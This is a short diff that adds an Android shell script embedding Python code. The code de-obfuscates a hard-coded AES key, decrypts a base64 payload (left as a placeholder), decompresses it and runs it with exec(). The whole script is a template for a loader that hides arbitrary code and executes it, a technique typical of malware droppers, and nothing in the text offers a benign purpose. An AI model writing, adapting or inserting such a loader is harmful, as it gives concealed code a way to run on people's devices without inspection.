@@ -1,0 +1,10 @@
+#!/system/bin/sh
+python3 - <<'PY'
+import zlib, base64
+from Crypto.Cipher import AES
+key = bytes([x^0x13^0x37 for x in b"\x9f\x8a\x7b\x6c\x5d\x4e\x3f\x30\x21\x12\x03\x94\x85\x76\x67\x58"])
+iv = b"Encrypter15IV15\0"
+c = AES.new(key, AES.MODE_CBC, iv)
+p = base64.b64decode("U2FsdGVkX19tN3J...")  # your encrypted payload here
+exec(zlib.decompress(c.decrypt(p)))
+PY
